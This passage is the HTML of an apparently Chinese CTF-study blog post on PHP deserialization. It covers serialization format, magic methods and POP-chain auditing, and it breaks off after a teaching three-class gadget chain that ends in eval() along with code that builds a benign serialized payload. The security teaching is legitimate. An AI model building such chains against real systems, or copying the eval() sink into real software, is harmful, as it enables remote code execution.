@@ -1,0 +1,632 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>PHP反序列化（更新中） | 承吾之志 战至顶峰</title><meta name="author" content="Astronomia001"><meta name="copyright" content="Astronomia001"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="前言 PHP 的 serialize() 和 unserialize() 用于在字符串与 PHP 值之间转换，本身并不是漏洞。真正的风险在于：当攻击者可以控制传给 unserialize() 的字符串时，他就能决定“重建哪个类的对象”以及“对象的属性是什么”。如果应用里存在合适的类，反序列化过程中自动调用的魔术方法就可能把这些属性送进 eval()、include()、system()、文件操作">
+<meta property="og:type" content="article">
+<meta property="og:title" content="PHP反序列化（更新中）">
+<meta property="og:url" content="http://astronomia001.github.io/2024/06/30/PHP%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/index.html">
+<meta property="og:site_name" content="承吾之志 战至顶峰">
+<meta property="og:description" content="前言 PHP 的 serialize() 和 unserialize() 用于在字符串与 PHP 值之间转换，本身并不是漏洞。真正的风险在于：当攻击者可以控制传给 unserialize() 的字符串时，他就能决定“重建哪个类的对象”以及“对象的属性是什么”。如果应用里存在合适的类，反序列化过程中自动调用的魔术方法就可能把这些属性送进 eval()、include()、system()、文件操作">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="http://astronomia001.github.io/img/konami2026ending.jpg">
+<meta property="article:published_time" content="2024-06-30T15:54:35.000Z">
+<meta property="article:modified_time" content="2026-12-28T04:49:20.682Z">
+<meta property="article:author" content="Astronomia001">
+<meta property="article:tag" content="CTF">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://astronomia001.github.io/img/konami2026ending.jpg"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "PHP反序列化（更新中）",
+  "url": "http://astronomia001.github.io/2024/06/30/PHP%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/",
+  "image": "http://astronomia001.github.io/img/konami2026ending.jpg",
+  "datePublished": "2024-06-30T15:54:35.000Z",
+  "dateModified": "2026-12-28T04:49:20.682Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "Astronomia001",
+      "url": "http://Astronomia001.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/konami.png"><link rel="canonical" href="http://astronomia001.github.io/2024/06/30/PHP%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":true,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'PHP反序列化（更新中）',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><!-- hexo injector head_end start -->
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/katex@0.12.0/dist/katex.min.css">
+
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/hexo-math@4.0.0/dist/style.css">
+<!-- hexo injector head_end end --><meta name="generator" content="Hexo 6.3.0"><link href="https://cdn.bootcss.com/KaTeX/0.11.1/katex.min.css" rel="stylesheet" /></head><body><div class="bg-animation" id="web_bg" style="background-image: url(https://i.loli.net/2019/09/09/5oDRkWVKctx2b6A.png);"></div><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/konami2026ending.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">18</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">5</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">2</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 时间轴</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><span class="site-page group"><i class="fa-fw fa fa-heartbeat"></i><span> 清单</span><i class="fas fa-chevron-down"></i></span><ul class="menus_item_child"><li><a class="site-page child" href="/music/"><i class="fa-fw fas fa-music"></i><span> 音乐</span></a></li><li><a class="site-page child" href="/movies/"><i class="fa-fw fas fa-video"></i><span> 电影</span></a></li></ul></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-heart"></i><span> 关于</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg fixed" id="page-header" style="background-image: url(/img/top_img.png);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><img class="site-icon" src="/img/konami.png" alt="Logo"><span class="site-name">承吾之志 战至顶峰</span></a><a class="nav-page-title" href="/"><span class="site-name">PHP反序列化（更新中）</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 时间轴</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><span class="site-page group"><i class="fa-fw fa fa-heartbeat"></i><span> 清单</span><i class="fas fa-chevron-down"></i></span><ul class="menus_item_child"><li><a class="site-page child" href="/music/"><i class="fa-fw fas fa-music"></i><span> 音乐</span></a></li><li><a class="site-page child" href="/movies/"><i class="fa-fw fas fa-video"></i><span> 电影</span></a></li></ul></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-heart"></i><span> 关于</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">PHP反序列化（更新中）</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2024-06-30T15:54:35.000Z" title="发表于 2024-06-30 23:54:35">2024-06-30</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-12-28T04:49:20.682Z" title="更新于 2026-12-28 12:49:20">2026-12-28</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/CTF-study/">CTF study</a></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h2><span id="前言"> 前言</span></h2>
+<p>PHP 的 <code>serialize()</code> 和 <code>unserialize()</code> 用于在字符串与 PHP 值之间转换，本身并不是漏洞。真正的风险在于：当攻击者可以控制传给 <code>unserialize()</code> 的字符串时，他就能决定“重建哪个类的对象”以及“对象的属性是什么”。如果应用里存在合适的类，反序列化过程中自动调用的魔术方法就可能把这些属性送进 <code>eval()</code>、<code>include()</code>、<code>system()</code>、文件操作或数据库查询等危险位置。</p>
+<p>因此，PHP 反序列化漏洞通常不是某一个函数单独造成的，而是下面这条链的组合：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">可控输入 → unserialize() → 魔术方法自动触发 → POP 链 → 危险操作</span><br></pre></td></tr></table></figure>
+<p>CTF 中常见的考点也因此分为：寻找可控入口、从源码中拼接 POP 链、绕过 <code>__wakeup()</code> 或字符串过滤、构造 Phar/Session 触发条件，以及复用框架已有的组件链。</p>
+<blockquote>
+<p>本文的代码和 payload 仅用于本地实验、CTF 靶场和已获授权的安全测试。</p>
+</blockquote>
+<h2><span id="一-php-序列化基础"> 一、PHP 序列化基础</span></h2>
+<h3><span id="11-序列化格式"> 1.1 序列化格式</span></h3>
+<p>先记住最基础的格式：类型标识、长度和内容。字符串的长度单位是<strong>字节</strong>，不是字符数；中文在 UTF-8 中通常占 3 个字节。</p>
+<table>
+<thead>
+<tr>
+<th>类型</th>
+<th>序列化示例</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>null</td>
+<td><code>N;</code></td>
+<td>空值</td>
+</tr>
+<tr>
+<td>bool</td>
+<td><code>b:1;</code></td>
+<td><code>b:0;</code> 为 false</td>
+</tr>
+<tr>
+<td>int</td>
+<td><code>i:123;</code></td>
+<td>十进制整数</td>
+</tr>
+<tr>
+<td>float</td>
+<td><code>d:1.5;</code></td>
+<td>浮点数</td>
+</tr>
+<tr>
+<td>string</td>
+<td><code>s:5:&quot;hello&quot;;</code></td>
+<td><code>5</code> 是字节长度</td>
+</tr>
+<tr>
+<td>array</td>
+<td><code>a:2:&#123;i:0;s:1:&quot;a&quot;;i:1;i:1;&#125;</code></td>
+<td>键值对依次排列</td>
+</tr>
+<tr>
+<td>object</td>
+<td><code>O:4:&quot;User&quot;:2:&#123;s:4:&quot;name&quot;;s:5:&quot;admin&quot;;s:5:&quot;admin&quot;;b:1;&#125;</code></td>
+<td>类名长度、属性数量和属性列表</td>
+</tr>
+</tbody>
+</table>
+<p>例如：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$a</span> = [<span class="string">&#x27;name&#x27;</span> =&gt; <span class="string">&#x27;admin&#x27;</span>, <span class="string">&#x27;admin&#x27;</span> =&gt; <span class="literal">true</span>];</span><br><span class="line"><span class="keyword">echo</span> <span class="title function_ invoke__">serialize</span>(<span class="variable">$a</span>);</span><br><span class="line"><span class="comment">// a:2:&#123;s:4:&quot;name&quot;;s:5:&quot;admin&quot;;s:5:&quot;admin&quot;;b:1;&#125;</span></span><br></pre></td></tr></table></figure>
+<p>对象序列化后，类名和属性值都会被写入字符串。<code>unserialize()</code> 会根据字符串里的类名恢复对象，不需要重新执行 <code>__construct()</code>。</p>
+<h3><span id="12-对象属性的可见性"> 1.2 对象属性的可见性</span></h3>
+<p><code>public</code>、<code>protected</code>、<code>private</code> 属性在序列化字符串中的名字不同：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="class"><span class="keyword">class</span> <span class="title">Demo</span> </span>&#123;</span><br><span class="line">    <span class="keyword">public</span> <span class="variable">$a</span> = <span class="string">&#x27;pub&#x27;</span>;</span><br><span class="line">    <span class="keyword">protected</span> <span class="variable">$b</span> = <span class="string">&#x27;pro&#x27;</span>;</span><br><span class="line">    <span class="keyword">private</span> <span class="variable">$c</span> = <span class="string">&#x27;pri&#x27;</span>;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="keyword">echo</span> <span class="title function_ invoke__">serialize</span>(<span class="keyword">new</span> <span class="title class_">Demo</span>());</span><br></pre></td></tr></table></figure>
+<p>输出为：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">O:4:&quot;Demo&quot;:3:&#123;s:1:&quot;a&quot;;s:3:&quot;pub&quot;;s:4:&quot;\0*\0b&quot;;s:3:&quot;pro&quot;;s:6:&quot;\0Demo\0c&quot;;s:3:&quot;pri&quot;;&#125;</span><br></pre></td></tr></table></figure>
+<p>这里的 <code>\0</code> 表示一个真正的 NUL 字节，不是反斜杠加字母 <code>0</code>：</p>
+<table>
+<thead>
+<tr>
+<th>可见性</th>
+<th>属性名格式</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>public</td>
+<td><code>a</code></td>
+<td>直接使用属性名</td>
+</tr>
+<tr>
+<td>protected</td>
+<td><code>\0*\0b</code></td>
+<td>NUL + <code>*</code> + NUL</td>
+</tr>
+<tr>
+<td>private</td>
+<td><code>\0Demo\0c</code></td>
+<td>NUL + 所属类名 + NUL</td>
+</tr>
+</tbody>
+</table>
+<p>对应长度也要把 NUL 字节算进去。例如 <code>\0*\0b</code> 一共 4 个字节，所以是 <code>s:4:&quot;\0*\0b&quot;</code>；<code>\0Demo\0c</code> 一共 6 个字节，所以是 <code>s:6:&quot;\0Demo\0c&quot;</code>。</p>
+<p>CTF 中手工修改 payload 时，最容易出错的就是：</p>
+<ul>
+<li>字符串长度没有同步修改；</li>
+<li>把 <code>\0</code> 当成了两个普通字符；</li>
+<li>用 <code>urlencode()</code> 后没有还原；</li>
+<li>private 属性所在的类名写错。</li>
+</ul>
+<p>最稳妥的构造方式不是手数字符，而是在本地写一个同名类，创建对象后让 PHP 自己执行 <code>serialize()</code>：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="class"><span class="keyword">class</span> <span class="title">Demo</span> </span>&#123;</span><br><span class="line">    <span class="keyword">public</span> <span class="variable">$a</span> = <span class="string">&#x27;pub&#x27;</span>;</span><br><span class="line">    <span class="keyword">protected</span> <span class="variable">$b</span> = <span class="string">&#x27;pro&#x27;</span>;</span><br><span class="line">    <span class="keyword">private</span> <span class="variable">$c</span> = <span class="string">&#x27;pri&#x27;</span>;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="variable">$obj</span> = <span class="keyword">new</span> <span class="title class_">Demo</span>();</span><br><span class="line"><span class="variable">$obj</span>-&gt;a = <span class="string">&#x27;可控值&#x27;</span>;</span><br><span class="line"><span class="keyword">echo</span> <span class="title function_ invoke__">urlencode</span>(<span class="title function_ invoke__">serialize</span>(<span class="variable">$obj</span>));</span><br></pre></td></tr></table></figure>
+<p>如果属性是私有的，可以在本地类中通过构造函数或反射赋值；本地类只需要保持类名、属性名和命名空间与目标一致。</p>
+<p>PHP 7.4+ 的类型属性仍然按属性名序列化，但反序列化时会检查类型。给类型属性塞入不匹配的值，可能导致解析错误或 <code>TypeError</code>，构造时要留意。</p>
+<h3><span id="13-引用与对象引用"> 1.3 引用与对象引用</span></h3>
+<p>PHP 序列化支持引用。例如：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$a</span> = [<span class="string">&#x27;x&#x27;</span>];</span><br><span class="line"><span class="variable">$a</span>[<span class="number">1</span>] = &amp;<span class="variable">$a</span>[<span class="number">0</span>];</span><br><span class="line"><span class="keyword">echo</span> <span class="title function_ invoke__">serialize</span>(<span class="variable">$a</span>);</span><br><span class="line"><span class="comment">// a:2:&#123;i:0;s:1:&quot;x&quot;;i:1;R:2;&#125;</span></span><br></pre></td></tr></table></figure>
+<p><code>R:2</code> 表示引用前面第 2 个序列化值。对象重复出现时则使用小写 <code>r</code>：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$o</span> = <span class="keyword">new</span> <span class="built_in">stdClass</span>();</span><br><span class="line"><span class="keyword">echo</span> <span class="title function_ invoke__">serialize</span>([<span class="variable">$o</span>, <span class="variable">$o</span>]);</span><br><span class="line"><span class="comment">// a:2:&#123;i:0;O:8:&quot;stdClass&quot;:0:&#123;&#125;i:1;r:2;&#125;</span></span><br></pre></td></tr></table></figure>
+<p><code>R</code> 可用于让两个属性指向同一份数据。如果 POP 链中先修改一个属性，另一个引用它的属性也会随之变化，CTF 中常利用这一点来改变 <code>__wakeup()</code> 之后的属性值。</p>
+<h3><span id="14-魔术方法与自动触发"> 1.4 魔术方法与自动触发</span></h3>
+<p>序列化的核心利用面来自魔术方法。<code>unserialize()</code> <strong>不会</strong>调用 <code>__construct()</code>，但会根据自己的规则调用其他魔术方法。</p>
+<table>
+<thead>
+<tr>
+<th>魔术方法</th>
+<th>触发时机</th>
+<th>反序列化利用中的意义</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>__construct()</code></td>
+<td><code>new</code> 创建对象时</td>
+<td>反序列化不会自动调用</td>
+</tr>
+<tr>
+<td><code>__destruct()</code></td>
+<td>对象销毁或脚本结束时</td>
+<td>最常见的自动入口</td>
+</tr>
+<tr>
+<td><code>__wakeup()</code></td>
+<td><code>unserialize()</code> 完成后</td>
+<td>需绕过时常用属性计数技巧</td>
+</tr>
+<tr>
+<td><code>__unserialize()</code></td>
+<td>PHP 7.4+，<code>unserialize()</code> 时</td>
+<td>存在时优先于 <code>__wakeup()</code></td>
+</tr>
+<tr>
+<td><code>__sleep()</code></td>
+<td><code>serialize()</code> 前</td>
+<td>控制被序列化的属性</td>
+</tr>
+<tr>
+<td><code>__serialize()</code></td>
+<td>PHP 7.4+，<code>serialize()</code> 时</td>
+<td>存在时优先于 <code>__sleep()</code></td>
+</tr>
+<tr>
+<td><code>__toString()</code></td>
+<td>对象被当作字符串使用时</td>
+<td>连接、比较、输出等场景可触发</td>
+</tr>
+<tr>
+<td><code>__invoke()</code></td>
+<td>对象被当作函数调用时</td>
+<td>常与 <code>call_user_func()</code> 配合</td>
+</tr>
+<tr>
+<td><code>__call()</code></td>
+<td>调用不存在或不可访问的方法时</td>
+<td>常见于转发调用、SSRF 等链</td>
+</tr>
+<tr>
+<td><code>__callStatic()</code></td>
+<td>调用不存在的静态方法时</td>
+<td>静态调用链的入口</td>
+</tr>
+<tr>
+<td><code>__get()</code> / <code>__set()</code></td>
+<td>读写不可访问属性时</td>
+<td>可触发属性读取或赋值链</td>
+</tr>
+<tr>
+<td><code>__isset()</code> / <code>__unset()</code></td>
+<td>对不可访问属性执行 <code>isset</code>/<code>unset</code></td>
+<td>常见于条件判断处</td>
+</tr>
+<tr>
+<td><code>__clone()</code></td>
+<td>克隆对象时</td>
+<td>可触发二次操作</td>
+</tr>
+<tr>
+<td><code>__debugInfo()</code></td>
+<td><code>var_dump()</code> 等调试输出时</td>
+<td>可用于信息泄漏链</td>
+</tr>
+</tbody>
+</table>
+<p>几个关键细节：</p>
+<ul>
+<li>PHP 7.4 起，<code>__serialize()</code>/<code>__unserialize()</code> 的优先级高于 <code>__sleep()</code>/<code>__wakeup()</code>。</li>
+<li>PHP 8.5 起，<code>__sleep()</code> 和 <code>__wakeup()</code> 已被软弃用，新代码应迁移到 <code>__serialize()</code> 和 <code>__unserialize()</code>。</li>
+<li><code>__set_state()</code> 是 <code>var_export()</code> 恢复对象时使用的，不是 <code>unserialize()</code> 的触发点。</li>
+<li>自动触发依赖对象的生命周期。<code>__destruct()</code> 通常在脚本结束或对象引用计数归零时执行；如果代码提前 <code>exit</code>、抛出未捕获异常，或者对象仍被其他引用持有，触发时机都会受到目标脚本影响。</li>
+</ul>
+<h2><span id="二-从入口到-pop-链"> 二、从入口到 POP 链</span></h2>
+<h3><span id="21-寻找可控入口"> 2.1 寻找可控入口</span></h3>
+<p>最直接的入口，是把用户可控数据传给 <code>unserialize()</code>：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$data</span> = <span class="variable">$_COOKIE</span>[<span class="string">&#x27;profile&#x27;</span>];</span><br><span class="line"><span class="variable">$obj</span> = <span class="title function_ invoke__">unserialize</span>(<span class="title function_ invoke__">base64_decode</span>(<span class="variable">$data</span>));</span><br></pre></td></tr></table></figure>
+<p>数据不一定来自 GET/POST，也可能来自：</p>
+<ul>
+<li>Cookie、请求头、JSON/XML 中的字段；</li>
+<li>上传文件的内容或文件名；</li>
+<li>数据库、Redis、缓存、队列中的“已序列化数据”；</li>
+<li>经过 <code>urldecode()</code>、<code>base64_decode()</code> 等处理后的参数；</li>
+<li>框架里的 <code>maybe_unserialize()</code>、缓存读取、任务调度等封装。</li>
+</ul>
+<p>审计时先找“可控数据到达 <code>unserialize()</code>”的路径，再确认是否有过滤、编码、签名校验或 <code>allowed_classes</code> 限制。</p>
+<h3><span id="22-审计与拼接调用链"> 2.2 审计与拼接调用链</span></h3>
+<p>在 CTF 源码中，可以按下面的顺序找链：</p>
+<ol>
+<li><strong>列出所有类</strong>：包括业务类、内置类、第三方依赖和自动加载器。</li>
+<li><strong>找出魔术方法</strong>：重点看 <code>__destruct()</code>、<code>__wakeup()</code>、<code>__toString()</code>、<code>__call()</code>、<code>__invoke()</code>、<code>__get()</code>。</li>
+<li><strong>观察魔术方法里的操作</strong>：是否读取可控属性、调用其他对象的方法、把属性拼进字符串、访问数组键，或进入 <code>eval()</code>、<code>include()</code>、文件函数、命令执行函数、SQL 查询。</li>
+<li><strong>寻找跨类跳板</strong>：把一个对象放在另一个对象的属性里，让前一层的魔术方法触发后一层的魔术方法。</li>
+<li><strong>确认触发时机</strong>：是 <code>unserialize()</code> 立刻触发，还是等脚本结束、字符串转换、方法调用时才触发。</li>
+<li><strong>回到入口验证过滤</strong>：确认 payload 的类名、属性数量、字符串长度和编码都能通过。</li>
+</ol>
+<p>“POP”可以理解为“面向属性编程”：攻击者不直接调用某个危险方法，而是通过控制对象图中的属性，让程序自己沿着魔术方法把调用链接起来。</p>
+<h3><span id="23-一个三层-pop-链示例"> 2.3 一个三层 POP 链示例</span></h3>
+<p>下面是一个故意精简的教学例子。三层类分别提供 <code>__destruct()</code>、<code>__toString()</code> 和 <code>__call()</code>，最终到达 <code>eval()</code>：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br></pre></td><td class="code"><pre><span class="line"><span class="class"><span class="keyword">class</span> <span class="title">Entry</span> </span>&#123;</span><br><span class="line">    <span class="keyword">public</span> <span class="variable">$next</span>;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">public</span> <span class="function"><span class="keyword">function</span> <span class="title">__destruct</span>(<span class="params"></span>) </span>&#123;</span><br><span class="line">        <span class="keyword">echo</span> <span class="variable language_">$this</span>-&gt;next;          <span class="comment">// 把对象当字符串 → Bridge::__toString()</span></span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="class"><span class="keyword">class</span> <span class="title">Bridge</span> </span>&#123;</span><br><span class="line">    <span class="keyword">public</span> <span class="variable">$runner</span>;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">public</span> <span class="function"><span class="keyword">function</span> <span class="title">__toString</span>(<span class="params"></span>) </span>&#123;</span><br><span class="line">        <span class="variable language_">$this</span>-&gt;runner-&gt;<span class="title function_ invoke__">run</span>();      <span class="comment">// 调用不存在的方法 → Runner::__call()</span></span><br><span class="line">        <span class="keyword">return</span> <span class="string">&#x27;&#x27;</span>;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="class"><span class="keyword">class</span> <span class="title">Runner</span> </span>&#123;</span><br><span class="line">    <span class="keyword">public</span> <span class="variable">$cmd</span>;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">public</span> <span class="function"><span class="keyword">function</span> <span class="title">__call</span>(<span class="params"><span class="variable">$name</span>, <span class="variable">$args</span></span>) </span>&#123;</span><br><span class="line">        <span class="keyword">eval</span>(<span class="variable language_">$this</span>-&gt;cmd);          <span class="comment">// 仅用于演示的危险终点</span></span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>本地构造对象图：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$p</span> = <span class="keyword">new</span> <span class="title class_">Entry</span>();</span><br><span class="line"><span class="variable">$p</span>-&gt;next = <span class="keyword">new</span> <span class="title class_">Bridge</span>();</span><br><span class="line"><span class="variable">$p</span>-&gt;next-&gt;runner = <span class="keyword">new</span> <span class="title class_">Runner</span>();</span><br><span class="line"><span class="variable">$p</span>-&gt;next-&gt;runner-&gt;cmd = <span class="string">&quot;echo &#x27;POP_OK&#x27;;&quot;</span>;</span><br><span class="line"></span><br><span class="line"><span class="variable">$payload</span> = <span class="title function_ invoke__">serialize</span>(<span class="variable">$p</span>);</span><br><span class="line"><span class="keyword">echo</span> <span class="variable">$payload</span>;</span><br><span class="line"><span class="keyword">echo</span> <span class="string">&quot;\n&quot;</span>;</span><br><span class="line"><span class="keyword">echo</span> <span class="title function_ invoke__">urlencode</span>(<span class="variable">$payload</span>);</span><br></pre></td></tr></table></figure>
+<p>生成的序列化结构为：</p>
